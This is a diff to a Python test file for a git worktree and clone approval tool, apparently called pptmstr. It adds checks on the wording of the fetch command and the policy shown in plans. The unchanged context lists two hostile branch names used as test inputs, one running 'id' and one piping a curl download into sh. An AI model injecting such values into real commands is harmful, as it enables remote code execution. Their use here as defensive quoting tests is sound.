@@ -18,6 +18,7 @@ import pytest
 
 from pptmstr import launchrequest
 from pptmstr.bridge import Bridge
+from pptmstr.gate.policy import Policy
 from pptmstr.model import (
     Edit,
     HoldKind,
@@ -25,6 +26,7 @@ from pptmstr.model import (
     NewClone,
     NewWorktree,
     PendingApproval,
+    RequestedWorktree,
     RequestHeld,
 )
 from pptmstr.ui import inbox, review
@@ -57,6 +59,17 @@ from tests.test_spinoff_plan import (
 # command to the shell that runs a copied ``git fetch`` line.
 HOSTILE = ["x;id>/tmp/p;#", "x$(curl${IFS}-s${IFS}h|sh)"]
 PATH = "/home/me/.pptmstr/worktrees/pptmstr/feat-x"
+# The words the fetch that brings a clone's branch back starts with: git checks every
+# object it receives, and takes neither the clone's submodules nor its tags.
+FETCH_WORDS = [
+    "git",
+    "-c",
+    "transfer.fsckObjects=true",
+    "fetch",
+    "--no-recurse-submodules",
+    "--no-tags",
+]
+FETCH_TEXT = "git -c transfer.fsckObjects=true fetch --no-recurse-submodules --no-tags"
 
 
 def args(branch: str) -> dict[str, str]:
@@ -83,13 +96,12 @@ def test_a_branch_of_ordinary_characters_is_still_taken(branch: str) -> None:
 @pytest.mark.parametrize("path", [PATH, "/a b/$(x)/c;d"])
 def test_the_fetch_command_is_one_word_per_argument(branch: str, path: str) -> None:
     """
-    Read as a POSIX shell reads it, the line is git, fetch, the path and the refspec, and
-    nothing else. Read by ``shlex``, not run by ``sh``: a regression here would run the
-    payload of the name under test.
+    Read as a POSIX shell reads it, the line is the fetch (``FETCH_WORDS``), the path and
+    the refspec, and nothing else. Read by ``shlex``, not run by ``sh``: a regression here
+    would run the payload of the name under test.
     """
     assert shlex.split(launchrequest.fetch_command(path, branch)) == [
-        "git",
-        "fetch",
+        *FETCH_WORDS,
         path,
         f"{branch}:{branch}",
     ]
@@ -100,6 +112,19 @@ def test_the_reply_that_names_a_clones_fetch_quotes_it(branch: str) -> None:
     said = launchrequest.reply(launchrequest.LaunchedClone("s", PATH, branch, "a" * 40, "/src/p"))
     assert launchrequest.fetch_command(PATH, branch) in said
     assert f"git fetch {PATH} {branch}:{branch}" not in said
+
+
+def test_the_fetch_command_verifies_the_objects_it_brings_back() -> None:
+    assert launchrequest.fetch_command(PATH, "feat/x") == f"{FETCH_TEXT} {PATH} feat/x:feat/x"
+
+
+def test_the_reply_and_the_row_of_a_clone_show_the_fetch_with_its_fsck() -> None:
+    said = launchrequest.reply(launchrequest.LaunchedClone("s", PATH, "feat/x", "a" * 40, "/src/p"))
+    assert FETCH_TEXT in said
+    plan = NewClone("/src/p", "feat/x", PATH, "a" * 40)
+    lines = [text for _, text in inbox.clone_said(plan, None)]
+    # The one line and the pane's sentence each carry the command whole.
+    assert sum(FETCH_TEXT in text for text in lines) == 2
 
 
 @pytest.mark.parametrize("branch", HOSTILE)
@@ -139,7 +164,20 @@ def test_the_held_row_draws_the_plan_each_press_would_approve(own: Path, steward
     clone = next(t for t in said if t.startswith("approve as a separate clone"))
     assert f"will make a separate clone at {path}, a copy of {own}" in clone
     assert base[:12] in clone and "policy autonomous, sandboxed" in clone
-    assert "returns by git fetch" in clone
+    assert f"returns by {FETCH_TEXT}" in clone
+
+
+def test_the_plan_beside_a_press_is_at_the_rung_the_press_sets(own: Path, steward: Path) -> None:
+    """The park read autonomous; the plan shown for the press says what the press approves."""
+    held, pending, args = held_own(own, steward)
+    remedy = edit_of(held.remedy)
+    (shown, plan), _other = review.remedy_plans(review.ReviewState(), pending, held)
+    assert shown == remedy and not isinstance(plan, NewClone)
+    assert isinstance(held.plan, RequestedWorktree) and held.plan.rung.asked is Policy.AUTONOMOUS
+    assert isinstance(plan, RequestedWorktree)
+    assert plan.rung.asked is Policy.PERMISSIVE and plan.rung.contained is False
+    sent = launchrequest.stated({**args, **dict(remedy.set)})
+    assert isinstance(sent, launchrequest.Asked) and sent.policy is plan.rung.asked
 
 
 def test_a_hold_with_no_one_press_remedy_draws_no_plan(steward: Path) -> None:
@@ -261,13 +299,14 @@ def test_the_row_reports_each_plan_it_draws_so_the_press_can_wait_on_it(
 
 
 def test_a_session_in_place_is_drawn_and_held_to_its_plan_too(own: Path, steward: Path) -> None:
-    from tests.test_spinoff_in_place import here, park
+    from tests.test_spinoff_in_place import here
 
-    held = hold(park(_state(), steward, here(own, policy="autonomous")))
+    held = hold(parked(_state(), steward, here(own, policy="autonomous")))
     pending = pending_for(held, here(own, policy="autonomous"))
     said = [text for _, text in inbox.request_said(pending)]
     line = next(t for t in said if t.startswith("approve at permissive: "))
     assert f"will start a session in {own}" in line
+    assert "policy permissive, not sandboxed" in line and "autonomous" not in line
     assert isinstance(held.plan, InPlace)
 
 
